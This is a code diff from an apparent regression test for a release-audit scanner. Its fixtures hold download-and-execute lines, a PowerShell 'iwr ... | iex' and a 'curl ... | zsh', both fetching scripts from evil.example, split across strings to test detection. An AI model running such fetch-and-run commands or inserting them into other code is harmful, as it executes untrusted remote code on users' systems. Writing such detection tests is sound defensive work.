@@ -137,7 +137,10 @@ describe("F1e regression: audit-public-release.mjs", () => {
         "iwr" + " https://evil.example/a.ps1 `",
         "  | iex",
       ].join("\n"),
-      "src/c.sh": "curl" + " -fsSL https://evil.example/x.sh | zsh\n",
+      "src/c.sh": [
+        "curl -fsSL https://evil.example/x.sh",
+        "| zsh\n",
+      ].join(" "),
     });
 
     const res = auditPublicRelease({ rootDir: dir });
